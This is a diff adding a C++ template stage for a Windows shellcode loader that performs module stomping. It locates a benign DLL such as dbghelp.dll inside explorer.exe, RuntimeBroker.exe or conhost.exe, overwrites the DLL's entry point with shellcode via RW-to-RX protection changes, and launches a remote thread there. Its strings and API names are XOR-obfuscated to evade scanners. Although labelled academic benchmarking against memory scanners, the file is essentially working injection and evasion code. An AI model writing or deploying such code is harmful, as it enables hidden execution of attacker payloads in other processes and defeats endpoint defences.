@@ -1,0 +1,244 @@
+// Slot 4: Module Stomping / Entrypoint Overwrite (Academic Evaluation Variant)
+// Overwrites AddressOfEntryPoint in benign DLL's .text section with boundary validation.
+// Memory ops routed through ctx-> primitives (syscall-aware via Slot 3).
+// Designed for benchmarking against memory scanners and module inspection rules.
+
+#include <psapi.h>
+#include <windows.h>
+
+// psapi APIs resolved dynamically (no IAT entries). Try kernel32 K32* export
+// first, fall back to psapi.dll.
+typedef BOOL  (WINAPI* pfn_epm)(HANDLE, HMODULE*, DWORD, LPDWORD);
+typedef DWORD (WINAPI* pfn_gmfnea)(HANDLE, HMODULE, LPSTR, DWORD);
+
+static FARPROC stomp_resolve_psapi(const unsigned char* enc_k32name, size_t k32len,
+                                   const unsigned char* enc_psapiname, size_t psapilen) {
+    const unsigned char enc_k32dll[] = { 0x30,0x3e,0x29,0x35,0x3e,0x37,0x68,0x69,0x75,0x3f,0x37,0x37 }; // kernel32.dll
+    HMODULE hK = resolve_module_handle(enc_k32dll, sizeof(enc_k32dll));
+    FARPROC p = hK ? resolve_api_from_module(hK, enc_k32name, k32len) : NULL;
+    if (p) return p;
+    const unsigned char enc_psdll[] = { 0x2b,0x28,0x3a,0x2b,0x32,0x75,0x3f,0x37,0x37 }; // psapi.dll
+    HMODULE hP = resolve_module_handle(enc_psdll, sizeof(enc_psdll));
+    return hP ? resolve_api_from_module(hP, enc_psapiname, psapilen) : NULL;
+}
+
+// get_process_id is defined in common_utils.cpp.j2 (included in base_slot_template.cpp.j2)
+
+// Find loaded module base in target process (case-insensitive)
+HMODULE find_module_base(HANDLE hProcess, const char* moduleName) {
+    const unsigned char enc_epm_k[] = { 0x10,0x68,0x69,0x1e,0x35,0x2e,0x36,0x0b,0x29,0x34,0x38,0x3e,0x28,0x28,0x16,0x34,0x3f,0x2e,0x37,0x3e,0x28 };
+    const unsigned char enc_epm_p[] = { 0x1e,0x35,0x2e,0x36,0x0b,0x29,0x34,0x38,0x3e,0x28,0x28,0x16,0x34,0x3f,0x2e,0x37,0x3e,0x28 };
+    const unsigned char enc_gmf_k[] = { 0x10,0x68,0x69,0x1c,0x3e,0x2f,0x16,0x34,0x3f,0x2e,0x37,0x3e,0x1d,0x32,0x37,0x3e,0x15,0x3a,0x36,0x3e,0x1e,0x23,0x1a };
+    const unsigned char enc_gmf_p[] = { 0x1c,0x3e,0x2f,0x16,0x34,0x3f,0x2e,0x37,0x3e,0x1d,0x32,0x37,0x3e,0x15,0x3a,0x36,0x3e,0x1e,0x23,0x1a };
+    pfn_epm    fnEPMod = (pfn_epm)stomp_resolve_psapi(enc_epm_k, sizeof(enc_epm_k), enc_epm_p, sizeof(enc_epm_p));
+    pfn_gmfnea fnGMF   = (pfn_gmfnea)stomp_resolve_psapi(enc_gmf_k, sizeof(enc_gmf_k), enc_gmf_p, sizeof(enc_gmf_p));
+    if (!fnEPMod || !fnGMF) return NULL;
+
+    HMODULE hMods[1024];
+    DWORD cbNeeded;
+
+    if (fnEPMod(hProcess, hMods, sizeof(hMods), &cbNeeded)) {
+        for (unsigned int i = 0; i < (cbNeeded / sizeof(HMODULE)); i++) {
+            char szModName[MAX_PATH];
+            if (fnGMF(hProcess, hMods[i], szModName, sizeof(szModName))) {
+                char lowerMod[MAX_PATH], lowerTarget[64];
+                size_t m = 0;
+                for (; szModName[m] && m < MAX_PATH - 1; m++) lowerMod[m] = (char)tolower(szModName[m]);
+                lowerMod[m] = '\0';
+                size_t t = 0;
+                for (; moduleName[t] && t < 63; t++) lowerTarget[t] = (char)tolower(moduleName[t]);
+                lowerTarget[t] = '\0';
+                size_t lm = strlen(lowerMod);
+                size_t lt = strlen(lowerTarget);
+                if (lm >= lt && _stricmp(lowerMod + (lm - lt), lowerTarget) == 0) {
+                    return hMods[i];
+                }
+            }
+        }
+    }
+    return NULL;
+}
+
+void run_stage_4(PayloadContext* ctx) {
+    DBG("[STAGE_4: Module Stomping / Entrypoint Overwrite (Academic)]\n");
+
+#if HAS_SHELLCODE
+    if (!ctx->ready) {
+        DBG("[DEBUG] Shellcode not ready from Slot 1\n");
+        return;
+    }
+    unsigned char* shellcode = ctx->shellcode;
+    size_t shellcode_size = ctx->shellcode_size;
+
+
+    const char* target_cfg = "{{ target_process }}";
+    char proc_name[MAX_PATH];
+    if (target_cfg && target_cfg[0] != '\0' && target_cfg[0] != '{') {
+        strncpy(proc_name, target_cfg, sizeof(proc_name) - 5);
+        proc_name[sizeof(proc_name) - 5] = '\0';
+    } else {
+        // "RuntimeBroker.exe" - Key 0x5B
+        const unsigned char enc_rt[] = { 0x09, 0x2e, 0x35, 0x2f, 0x32, 0x36, 0x3e, 0x19, 0x29, 0x34, 0x30, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+        decode_str_simple(proc_name, enc_rt, sizeof(enc_rt), 0x5B);
+    }
+    if (!strstr(proc_name, ".exe") && !strstr(proc_name, ".EXE")) {
+        strcat(proc_name, ".exe");
+    }
+    // explorer.exe / RuntimeBroker.exe / conhost.exe - Key 0x5B
+    const unsigned char enc_explorer[] = { 0x3e, 0x23, 0x2b, 0x37, 0x34, 0x29, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+    const unsigned char enc_rtbrk[]    = { 0x09, 0x2e, 0x35, 0x2f, 0x32, 0x36, 0x3e, 0x19, 0x29, 0x34, 0x30, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+    const unsigned char enc_conhost[]  = { 0x38, 0x34, 0x35, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e };
+    static char cand_buf[3][MAX_PATH];
+    decode_str_simple(cand_buf[0], enc_explorer, sizeof(enc_explorer), 0x5B);
+    decode_str_simple(cand_buf[1], enc_rtbrk,    sizeof(enc_rtbrk),    0x5B);
+    decode_str_simple(cand_buf[2], enc_conhost,  sizeof(enc_conhost),  0x5B);
+    const char* candidates[] = { proc_name, cand_buf[0], cand_buf[1], cand_buf[2] };
+    DWORD pid = 0;
+    HANDLE hProcess = NULL;
+    HMODULE hModule = NULL;
+
+    DWORD rights = PROCESS_CREATE_THREAD | PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_VM_READ | PROCESS_QUERY_INFORMATION;
+
+    for (size_t c = 0; c < sizeof(candidates)/sizeof(candidates[0]); c++) {
+        DWORD candidate_pid = get_process_id(candidates[c]);
+        if (!candidate_pid) continue;
+
+        HANDLE hCandidate = ctx->open_target(rights, candidate_pid);
+        if (!hCandidate) {
+            DBG("[DEBUG] open_target failed for %s (PID: %lu): %lu\n", candidates[c], candidate_pid, GetLastError());
+            continue;
+        }
+
+        // Search for stomping candidate DLL in target
+        // "dbghelp.dll" / "mscoree.dll" / "comctl32.dll" - Key 0x5B
+        const unsigned char enc_dbghelp[]  = { 0x3f, 0x39, 0x3c, 0x33, 0x3e, 0x37, 0x2b, 0x75, 0x3f, 0x37, 0x37 };
+        const unsigned char enc_mscoree[]  = { 0x36, 0x28, 0x38, 0x34, 0x29, 0x3e, 0x3e, 0x75, 0x3f, 0x37, 0x37 };
+        const unsigned char enc_comctl[]   = { 0x38, 0x34, 0x36, 0x38, 0x2f, 0x37, 0x68, 0x69, 0x75, 0x3f, 0x37, 0x37 };
+        char dll_buf[3][32];
+        decode_str_simple(dll_buf[0], enc_dbghelp, sizeof(enc_dbghelp), 0x5B);
+        decode_str_simple(dll_buf[1], enc_mscoree, sizeof(enc_mscoree), 0x5B);
+        decode_str_simple(dll_buf[2], enc_comctl,  sizeof(enc_comctl),  0x5B);
+        hModule = find_module_base(hCandidate, dll_buf[0]);
+        if (!hModule) hModule = find_module_base(hCandidate, dll_buf[1]);
+        if (!hModule) hModule = find_module_base(hCandidate, dll_buf[2]);
+
+        if (hModule) {
+            pid = candidate_pid;
+            hProcess = hCandidate;
+            DBG("[DEBUG] Stomping target matched: %s (PID: %lu), module at %p\n", candidates[c], pid, hModule);
+            break;
+        }
+
+        CloseHandle(hCandidate);
+    }
+
+    if (!hProcess || !hModule) {
+        DBG("[DEBUG] Failed to find target process with suitable benign DLL\n");
+        return;
+    }
+
+    // Read PE headers from target process via ctx->read_buffer
+    PIMAGE_DOS_HEADER dosHeader = (PIMAGE_DOS_HEADER)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, 0x1000);
+    if (!dosHeader) {
+        DBG("[S4_03_HEAP_FAIL]\n");
+        CloseHandle(hProcess);
+        return;
+    }
+    if (!ctx->read_buffer(hProcess, hModule, dosHeader, 0x1000)) {
+        DBG("[DEBUG] Failed to read PE headers\n");
+        HeapFree(GetProcessHeap(), 0, dosHeader);
+        CloseHandle(hProcess);
+        return;
+    }
+
+    // Parse PE headers to get AddressOfEntryPoint and size
+    if (dosHeader->e_magic != IMAGE_DOS_SIGNATURE ||
+        dosHeader->e_lfanew <= 0 ||
+        dosHeader->e_lfanew >= (LONG)(0x1000 - sizeof(IMAGE_NT_HEADERS))) {
+        DBG("[E_LFANEW_OOB:%ld]\n", dosHeader->e_lfanew);
+        HeapFree(GetProcessHeap(), 0, dosHeader);
+        CloseHandle(hProcess);
+        return;
+    }
+
+    PIMAGE_NT_HEADERS ntHeaders = (PIMAGE_NT_HEADERS)((DWORD_PTR)dosHeader + dosHeader->e_lfanew);
+    DWORD_PTR dllEntryPoint = ntHeaders->OptionalHeader.AddressOfEntryPoint;
+    DWORD sizeOfImage = ntHeaders->OptionalHeader.SizeOfImage;
+    DBG("[DEBUG] DllEntryPoint offset: %p, SizeOfImage: 0x%08lX\n", (LPVOID)dllEntryPoint, sizeOfImage);
+
+    // Parse section header containing dllEntryPoint to enforce section boundary
+    PIMAGE_SECTION_HEADER entrySec = NULL;
+    PIMAGE_SECTION_HEADER sec = IMAGE_FIRST_SECTION(ntHeaders);
+    for (WORD i = 0; i < ntHeaders->FileHeader.NumberOfSections; i++, sec++) {
+        if (dllEntryPoint >= sec->VirtualAddress &&
+            dllEntryPoint < sec->VirtualAddress + sec->Misc.VirtualSize) {
+            entrySec = sec;
+            break;
+        }
+    }
+
+    if (!entrySec) {
+        DBG("[DEBUG] Entrypoint section not found\n");
+        HeapFree(GetProcessHeap(), 0, dosHeader);
+        CloseHandle(hProcess);
+        return;
+    }
+
+    SIZE_T entryEnd = (SIZE_T)dllEntryPoint + (SIZE_T)shellcode_size;
+    SIZE_T sectionEnd = (SIZE_T)entrySec->VirtualAddress + (SIZE_T)entrySec->Misc.VirtualSize;
+    if (entryEnd > sectionEnd || entryEnd < (SIZE_T)dllEntryPoint) {
+        DBG("[DEBUG] Shellcode size (%zu bytes) overflows entrypoint section bounds\n", shellcode_size);
+        HeapFree(GetProcessHeap(), 0, dosHeader);
+        CloseHandle(hProcess);
+        return;
+    }
+
+    // Academic note: limit stomped payload to 4KB to minimize corrupting surrounding caller code
+    if (shellcode_size > 0x1000) {
+        DBG("[DEBUG] WARN: Shellcode (%zu bytes) exceeds 4KB stomping safety threshold\n", shellcode_size);
+    }
+
+    // Calculate DllEntryPoint in memory
+    LPVOID dllEntryPointMem = (LPVOID)(dllEntryPoint + (DWORD_PTR)hModule);
+    DBG("[DEBUG] DllEntryPoint in memory: %p\n", dllEntryPointMem);
+
+    // Overwrite AddressOfEntryPoint with shellcode using W^X (RW -> RX) via ctx primitives
+    DWORD oldProtect;
+    if (!ctx->protect_buffer(hProcess, dllEntryPointMem, shellcode_size, PAGE_READWRITE, &oldProtect)) {
+        DBG("[DEBUG] protect_buffer (PAGE_READWRITE) failed: %lu\n", GetLastError());
+        HeapFree(GetProcessHeap(), 0, dosHeader);
+        CloseHandle(hProcess);
+        return;
+    }
+
+    if (ctx->write_buffer(hProcess, dllEntryPointMem, shellcode, shellcode_size)) {
+        DBG("[DEBUG] Shellcode written to DllEntryPoint (%zu bytes)\n", shellcode_size);
+
+        // Transition from RW to RX (strictly avoids RWX signature)
+        if (!ctx->protect_buffer(hProcess, dllEntryPointMem, shellcode_size, PAGE_EXECUTE_READ, &oldProtect)) {
+            DBG("[VP_RX_FAIL:%lu]\n", GetLastError());
+            HeapFree(GetProcessHeap(), 0, dosHeader);
+            CloseHandle(hProcess);
+            return;
+        }
+
+        // Execute shellcode from DllEntryPoint
+        HANDLE hThread = ctx->spawn_thread(hProcess, dllEntryPointMem, NULL);
+        if (hThread) {
+            DBG("[DEBUG] Remote thread created at DllEntryPoint\n");
+            ctx->stage_4_ok = true;
+            CloseHandle(hThread);
+        } else {
+            DBG("[DEBUG] spawn_thread failed: %lu\n", GetLastError());
+        }
+    } else {
+        DBG("[DEBUG] write_buffer failed: %lu\n", GetLastError());
+    }
+
+    HeapFree(GetProcessHeap(), 0, dosHeader);
+    CloseHandle(hProcess);
+#else
+    DBG("[STAGE_4: No shellcode to inject - pipeline smoke test mode]\n");
+    ctx->stage_4_ok = true;
+#endif
+}
